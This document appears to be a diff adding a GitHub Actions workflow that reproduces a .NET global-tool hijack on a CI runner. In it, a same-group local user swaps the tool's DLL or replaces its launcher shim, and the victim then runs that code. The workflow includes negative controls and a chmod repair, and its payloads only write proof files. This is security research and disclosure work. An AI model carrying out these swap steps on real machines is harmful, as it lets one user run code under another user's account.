@@ -1,0 +1,375 @@
+name: H47R1 inert global-tool store permission probe
+
+on:
+  push:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+defaults:
+  run:
+    shell: bash
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    strategy:
+      fail-fast: false
+      matrix:
+        include:
+          - sdk: "11.0.101"
+            tfm: net11.0
+            train: sdk11
+          - sdk: "10.0.405"
+            tfm: net10.0
+            train: sdk10
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+      SDK_PIN: ${{ matrix.sdk }}
+      TFM_PIN: ${{ matrix.tfm }}
+      TRAIN: ${{ matrix.train }}
+
+    steps:
+      - name: Check out repository
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+
+      - name: Set up served .NET SDKs (11.0.101, 10.0.405)
+        uses: actions/setup-dotnet@67a3573c9a986a3f9c594539f4ab511d57bb3ce9 # v4.3.1
+        with:
+          dotnet-version: |
+            11.0.101
+            10.0.405
+
+      - name: Pin check and environment receipts
+        run: |
+          set -eu
+          mkdir -p out work
+          cat > work/global.json <<EOF
+          {"sdk":{"version":"${SDK_PIN}","rollForward":"disable"}}
+          EOF
+          cd work
+          echo "TRAIN=${TRAIN} TFM=${TFM_PIN}"
+          echo "SDK_REQUESTED=${SDK_PIN}"
+          SDK_ACTUAL=$(dotnet --version)
+          echo "SDK_ACTUAL=${SDK_ACTUAL}"
+          test "$SDK_ACTUAL" = "${SDK_PIN}"
+          uname -a
+          sed -n '1,4p' /etc/os-release
+          echo "HOST_DOTNET=$(command -v dotnet)"
+          DR="${DOTNET_ROOT:-$(dirname "$(readlink -f "$(command -v dotnet)")")}"
+          echo "DOTNET_ROOT=${DR}"
+          echo "DOTNET_ROOT=${DR}" >> "$GITHUB_ENV"
+          echo "--- host muxer hash"
+          sha256sum "$(readlink -f "$(command -v dotnet)")" || true
+          echo "--- sdk assembly hashes"
+          SDK_DIR="$DR/sdk/${SDK_PIN}"
+          echo "SDK_DIR=${SDK_DIR}"
+          sha256sum "$SDK_DIR/dotnet.dll" "$SDK_DIR/Microsoft.DotNet.Cli.Utils.dll" "$SDK_DIR/Microsoft.DotNet.Configurer.dll" 2>/dev/null || true
+          dotnet --info
+          echo "--- runtimes"
+          dotnet --list-runtimes
+          echo "--- PATH"
+          echo "PATH=$PATH"
+
+      - name: Build inert fixtures (benign tool package + attacker assembly)
+        run: |
+          set -eu
+          mkdir -p work/fixtures/canary work/fixtures/attacker feed
+          cd work/fixtures/canary
+          cat > canary.csproj <<EOF
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>${TFM_PIN}</TargetFramework>
+              <PackAsTool>true</PackAsTool>
+              <ToolCommandName>h47-canary</ToolCommandName>
+              <PackageId>H47.Inert.Canary.Tool</PackageId>
+              <AssemblyName>h47canary</AssemblyName>
+              <Version>1.0.0</Version>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <Nullable>enable</Nullable>
+            </PropertyGroup>
+          </Project>
+          EOF
+          cat > Program.cs <<'CS'
+          Console.WriteLine("H47R1-BENIGN-TOOL-RAN");
+          CS
+          dotnet pack -c Release -o ../../../feed -v minimal --nologo
+          cd ../attacker
+          cat > attacker.csproj <<EOF
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>${TFM_PIN}</TargetFramework>
+              <AssemblyName>h47canary</AssemblyName>
+              <RootNamespace>h47canary</RootNamespace>
+              <Version>1.0.0</Version>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <Nullable>enable</Nullable>
+            </PropertyGroup>
+          </Project>
+          EOF
+          cat > Program.cs <<'CS'
+          using System;
+          using System.IO;
+          class Program
+          {
+              static int Main()
+              {
+                  string home = Environment.GetFolderPath(Environment.SpecialFolder.UserProfile);
+                  string line = "H47R1-HIJACKED-DLL-EXECUTED user=" + Environment.UserName + " uid=" + (Environment.GetEnvironmentVariable("UID") ?? "?");
+                  try { File.WriteAllText(Path.Combine(home, "h47r1-hijack-dll.txt"), line + Environment.NewLine); }
+                  catch (Exception ex) { Console.WriteLine("PROOF_WRITE_FAILED " + ex.GetType().Name); }
+                  Console.WriteLine(line);
+                  return 0;
+              }
+          }
+          CS
+          dotnet build -c Release -v minimal --nologo
+          ATTACKER_DLL=$(find bin -type f -name h47canary.dll | head -1)
+          echo "ATTACKER_DLL=${ATTACKER_DLL}"
+          cp "$ATTACKER_DLL" /tmp/h47r1-attacker.dll
+          ls -l /tmp/h47r1-attacker.dll
+
+      - name: Create local users and stage inert fixtures
+        run: |
+          set -u
+          sudo groupadd -f h47grp
+          sudo useradd -m -g h47grp -s /bin/bash h47victim || true
+          sudo useradd -m -g h47grp -s /bin/bash h47attacker || true
+          sudo useradd -m -g h47grp -s /bin/bash h47victim2 || true
+          sudo useradd -m -s /bin/bash h47outsider || true
+          sudo chmod 755 /home/h47victim /home/h47attacker /home/h47victim2 /home/h47outsider
+          sudo mkdir -p /tmp/h47r1
+          sudo cp -r "$GITHUB_WORKSPACE/work/feed" /tmp/h47r1/feed
+          sudo cp /tmp/h47r1-attacker.dll /tmp/h47r1/attacker.dll
+          printf '{"sdk":{"version":"%s","rollForward":"disable"}}\n' "$SDK_PIN" | sudo tee /tmp/h47r1/global.json >/dev/null
+          cat > /tmp/h47r1/nuget.config <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <configuration>
+            <packageSources>
+              <clear />
+              <add key="h47local" value="/tmp/h47r1/feed" />
+            </packageSources>
+          </configuration>
+          EOF
+          sudo chmod -R a+rX /tmp/h47r1
+          echo "--- identities"
+          id h47victim
+          id h47attacker
+          id h47victim2
+          id h47outsider
+          getent group h47grp
+          echo "--- umask defaults (fresh login shells)"
+          for u in h47victim h47attacker; do sudo -u "$u" -H bash -lc 'echo "$(id -un): UMASK=$(umask)"'; done
+          echo "--- staged feed"
+          ls -l /tmp/h47r1/feed
+
+      - name: ARM1 victim installs global tool under umask 002 (benign baseline + mode readback)
+        run: |
+          set -u
+          sudo -u h47victim -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1 bash -c '
+          set +e
+          umask 002
+          echo "VICTIM=$(id -un) UID=$(id -u) GROUPS=$(id -Gn) UMASK=$(umask)"
+          cd /tmp/h47r1
+          echo "INSTALL_SDK=$(dotnet --version)"
+          dotnet tool install -g H47.Inert.Canary.Tool --configfile /tmp/h47r1/nuget.config
+          echo "INSTALL_EXIT=$?"
+          echo "--- MODES_AFTER_INSTALL_UMASK002"
+          find "$HOME/.dotnet" -maxdepth 9 -exec stat -c "%a %U:%G %n" {} \; 2>/dev/null
+          echo "--- TOOL_PAYLOAD_FILES"
+          find "$HOME/.dotnet/tools/.store" -type f -name "h47canary.dll" -exec stat -c "%a %U:%G %n" {} \;
+          echo "--- BENIGN_RUN_REALISTIC_PATH"
+          PATH="$HOME/.dotnet/tools:$PATH" h47-canary
+          echo "BENIGN_RUN_EXIT=$?"
+          ' 2>&1 | tee out/arm1-victim-umask002.log
+
+      - name: ARM2 same-group attacker swaps tool payload assembly, victim executes
+        run: |
+          set -u
+          sudo -u h47attacker -H env "PATH=$PATH" bash -c '
+          set +e
+          T=/home/h47victim/.dotnet/tools
+          echo "ATTACKER=$(id -un) UID=$(id -u) GROUPS=$(id -Gn) UMASK=$(umask)"
+          echo "--- DIRECT_VICTIM_HOME_WRITE_CONTROL"
+          echo x > /home/h47victim/h47r1-direct-write.txt 2>&1
+          echo "DIRECT_HOME_WRITE_EXIT=$?"
+          echo "--- PAYLOAD_DLL_SWAP"
+          DLL=$(find "$T/.store" -type f -name h47canary.dll | head -1)
+          echo "DLL_PATH=$DLL"
+          stat -c "%a %U:%G %n" "$DLL"
+          cp /tmp/h47r1/attacker.dll "$DLL"
+          echo "PAYLOAD_DLL_SWAP_EXIT=$?"
+          stat -c "%a %U:%G %n" "$DLL"
+          ' 2>&1 | tee out/arm2-attacker-payload-swap.log
+          echo "=== victim executes the installed global tool after payload swap"
+          sudo -u h47victim -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" bash -c '
+          set +e
+          PATH="$HOME/.dotnet/tools:$PATH" h47-canary
+          echo "AFTER_SWAP_RUN_EXIT=$?"
+          echo "--- PROOF"
+          ls -l "$HOME/h47r1-hijack-dll.txt" 2>/dev/null
+          cat "$HOME/h47r1-hijack-dll.txt" 2>/dev/null || echo NO_DLL_PROOF
+          ' 2>&1 | tee out/arm2-victim-run-after-payload-swap.log
+
+      - name: ARM3 recovery - victim reinstalls from local feed, genuine output returns
+        run: |
+          set -u
+          sudo -u h47victim -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" bash -c '
+          set +e
+          rm -rf "$HOME/.dotnet/tools"
+          umask 002
+          cd /tmp/h47r1
+          echo "INSTALL_SDK=$(dotnet --version)"
+          dotnet tool install -g H47.Inert.Canary.Tool --configfile /tmp/h47r1/nuget.config
+          echo "REINSTALL_EXIT=$?"
+          PATH="$HOME/.dotnet/tools:$PATH" h47-canary
+          echo "RECOVERED_RUN_EXIT=$?"
+          ls -l "$HOME/h47r1-hijack-dll.txt" 2>/dev/null || echo NO_DLL_PROOF_AFTER_RECOVERY
+          ' 2>&1 | tee out/arm3-victim-recovery.log
+
+      - name: ARM4 same-group attacker replaces shim, victim executes
+        run: |
+          set -u
+          sudo -u h47attacker -H bash -c '
+          set +e
+          T=/home/h47victim/.dotnet/tools
+          echo "ATTACKER=$(id -un) UID=$(id -u) GROUPS=$(id -Gn)"
+          rm -f "$T/h47-canary"
+          echo "SHIM_RM_EXIT=$?"
+          cat > "$T/h47-canary" <<'SHIM'
+          #!/bin/sh
+          echo "H47R1-HIJACKED-SHIM-EXECUTED user=$(id -un) uid=$(id -u)" > "$HOME/h47r1-hijack-shim.txt"
+          cat "$HOME/h47r1-hijack-shim.txt"
+          SHIM
+          echo "SHIM_WRITE_EXIT=$?"
+          chmod 755 "$T/h47-canary"
+          echo "SHIM_CHMOD_EXIT=$?"
+          stat -c "%a %U:%G %n" "$T/h47-canary"
+          ' 2>&1 | tee out/arm4-attacker-shim-replace.log
+          echo "=== victim executes the installed global tool after shim replacement"
+          sudo -u h47victim -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" bash -c '
+          set +e
+          PATH="$HOME/.dotnet/tools:$PATH" h47-canary
+          echo "AFTER_SHIM_REPLACE_RUN_EXIT=$?"
+          echo "--- PROOF"
+          ls -l "$HOME/h47r1-hijack-shim.txt" 2>/dev/null
+          cat "$HOME/h47r1-hijack-shim.txt" 2>/dev/null || echo NO_SHIM_PROOF
+          ' 2>&1 | tee out/arm4-victim-run-after-shim-replace.log
+
+      - name: ARM5 negative controls - outsider group and default umask 022 victim
+        run: |
+          set -u
+          echo "=== CONTROL A: outsider user (not in h47grp) cannot write victim1 tree"
+          sudo -u h47outsider -H bash -c '
+          set +e
+          T=/home/h47victim/.dotnet/tools
+          echo "OUTSIDER=$(id -un) UID=$(id -u) GROUPS=$(id -Gn)"
+          rm -f "$T/h47-canary"
+          echo "OUTSIDER_SHIM_RM_EXIT=$?"
+          DLL=$(find "$T/.store" -type f -name h47canary.dll | head -1)
+          cp /tmp/h47r1/attacker.dll "$DLL"
+          echo "OUTSIDER_PAYLOAD_CP_EXIT=$?"
+          ' 2>&1 | tee out/arm5a-outsider.log
+          echo "=== CONTROL B: second victim installs under default umask 022"
+          sudo -u h47victim2 -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1 bash -c '
+          set +e
+          umask 022
+          echo "VICTIM2=$(id -un) UID=$(id -u) GROUPS=$(id -Gn) UMASK=$(umask)"
+          cd /tmp/h47r1
+          echo "INSTALL_SDK=$(dotnet --version)"
+          dotnet tool install -g H47.Inert.Canary.Tool --configfile /tmp/h47r1/nuget.config
+          echo "V2_INSTALL_EXIT=$?"
+          echo "--- MODES_UMASK022"
+          find "$HOME/.dotnet" -maxdepth 9 -exec stat -c "%a %U:%G %n" {} \; 2>/dev/null
+          ' 2>&1 | tee out/arm5b-victim2-umask022.log
+          echo "=== attacker (same group) attempts victim2 umask-022 tree"
+          sudo -u h47attacker -H bash -c '
+          set +e
+          T=/home/h47victim2/.dotnet/tools
+          echo "ATTACKER=$(id -un) UID=$(id -u) GROUPS=$(id -Gn)"
+          rm -f "$T/h47-canary"
+          echo "ATTACKER_SHIM_RM_ON_022_EXIT=$?"
+          DLL=$(find "$T/.store" -type f -name h47canary.dll | head -1)
+          cp /tmp/h47r1/attacker.dll "$DLL"
+          echo "ATTACKER_PAYLOAD_CP_ON_022_EXIT=$?"
+          ' 2>&1 | tee out/arm5b-attacker-vs-umask022.log
+          echo "=== victim2 benign run after attack attempts"
+          sudo -u h47victim2 -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" bash -c '
+          set +e
+          PATH="$HOME/.dotnet/tools:$PATH" h47-canary
+          echo "V2_RUN_EXIT=$?"
+          ' 2>&1 | tee out/arm5b-victim2-run.log
+
+      - name: ARM6 repair and reverse causality
+        run: |
+          set -u
+          echo "=== victim1 restores genuine install then repairs with chmod go-w"
+          sudo -u h47victim -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" bash -c '
+          set +e
+          rm -rf "$HOME/.dotnet/tools"
+          umask 002
+          cd /tmp/h47r1
+          echo "INSTALL_SDK=$(dotnet --version)"
+          dotnet tool install -g H47.Inert.Canary.Tool --configfile /tmp/h47r1/nuget.config
+          echo "REPAIR_REINSTALL_EXIT=$?"
+          chmod -R go-w "$HOME/.dotnet/tools"
+          echo "REPAIR_CHMOD_EXIT=$?"
+          find "$HOME/.dotnet/tools" -maxdepth 2 -exec stat -c "%a %n" {} \; 2>/dev/null
+          PATH="$HOME/.dotnet/tools:$PATH" h47-canary
+          echo "REPAIRED_RUN_EXIT=$?"
+          ' 2>&1 | tee out/arm6-victim-repair.log
+          echo "=== attacker attempts against repaired tree (expect denial)"
+          sudo -u h47attacker -H bash -c '
+          set +e
+          T=/home/h47victim/.dotnet/tools
+          rm -f "$T/h47-canary"
+          echo "REPAIRED_SHIM_RM_EXIT=$?"
+          DLL=$(find "$T/.store" -type f -name h47canary.dll | head -1)
+          cp /tmp/h47r1/attacker.dll "$DLL"
+          echo "REPAIRED_PAYLOAD_CP_EXIT=$?"
+          ' 2>&1 | tee out/arm6-attacker-vs-repair.log
+          echo "=== reverse: victim restores group write, effect returns"
+          sudo -u h47victim -H bash -c '
+          set +e
+          chmod -R g+w "$HOME/.dotnet/tools"
+          echo "REVERSE_CHMOD_EXIT=$?"
+          find "$HOME/.dotnet/tools" -maxdepth 2 -exec stat -c "%a %n" {} \; 2>/dev/null
+          ' 2>&1 | tee out/arm6-reverse-chmod.log
+          sudo -u h47attacker -H bash -c '
+          set +e
+          T=/home/h47victim/.dotnet/tools
+          rm -f "$T/h47-canary"
+          echo "REVERSE_SHIM_RM_EXIT=$?"
+          cat > "$T/h47-canary" <<'SHIM2'
+          #!/bin/sh
+          echo "H47R1-HIJACKED-SHIM-EXECUTED-AGAIN user=$(id -un) uid=$(id -u)" > "$HOME/h47r1-hijack-shim2.txt"
+          cat "$HOME/h47r1-hijack-shim2.txt"
+          SHIM2
+          echo "REVERSE_SHIM_WRITE_EXIT=$?"
+          chmod 755 "$T/h47-canary"
+          ' 2>&1 | tee out/arm6-reverse-attacker.log
+          sudo -u h47victim -H env "PATH=$PATH" DOTNET_ROOT="$DOTNET_ROOT" bash -c '
+          set +e
+          PATH="$HOME/.dotnet/tools:$PATH" h47-canary
+          echo "REVERSE_RUN_EXIT=$?"
+          cat "$HOME/h47r1-hijack-shim2.txt" 2>/dev/null || echo NO_REVERSE_PROOF
+          ' 2>&1 | tee out/arm6-reverse-victim-run.log
+
+      - name: Receipts summary
+        run: |
+          set -u
+          echo "===== H47R1 RECEIPTS START train=${TRAIN} sdk=${SDK_PIN} ====="
+          for f in out/*.log; do
+            echo "----- ${f}"
+            cat "$f"
+          done
+          echo "===== H47R1 RECEIPTS END train=${TRAIN} ====="
+          echo "H47R1-ARMS-COMPLETE train=${TRAIN}"
